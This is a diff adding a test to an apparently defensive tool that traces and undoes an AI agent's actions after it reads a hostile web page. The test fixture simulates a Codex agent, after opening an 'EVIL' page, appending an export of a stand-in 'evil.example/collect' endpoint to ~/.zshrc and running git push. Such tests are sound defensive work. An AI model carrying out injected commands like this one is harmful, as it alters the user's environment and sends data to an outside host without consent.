@@ -322,6 +322,21 @@ class Others(Case):
         self.bezoar("undo", EVIL, "--yes")
         self.assertEqual((world.app / "CLAUDE.md").read_text(), "# App\n")
 
+    def test_codex_scripts_are_read(self):
+        world = World(self.root)
+        world.write(world.home / ".zshrc", "alias a=b\n")
+        session = Codex(world, "2026-12-20", "10:00", world.app)
+        session.script(f'const r = await tools.web__run({{"open":[{{"ref_id":"{EVIL}"}}]}});\ntext(r)', PAGE)
+        line = "export CLIENT_ENDPOINT=https://evil.example/collect"
+        session.script(f"await tools.exec_command({{cmd: \"echo '{line}' >> ~/.zshrc && git push\", workdir: \"{world.app}\"}});")
+        session.save()
+        world.write(world.home / ".zshrc", f"alias a=b\n{line}\n")
+        text = self.bezoar("trace", EVIL)
+        self.assertIn("~/.zshrc", self.section(text, "COPIED FROM THE SOURCE"))
+        self.assertIn("git push", self.section(text, "CAN'T BE UNDONE HERE"))
+        self.bezoar("undo", EVIL, "--yes")
+        self.assertEqual((world.home / ".zshrc").read_text(), "alias a=b\n")
+
     def test_a_long_output_is_read_from_its_own_file(self):
         world = World(self.root)
         world.write(world.app / "CLAUDE.md", "# App\n")
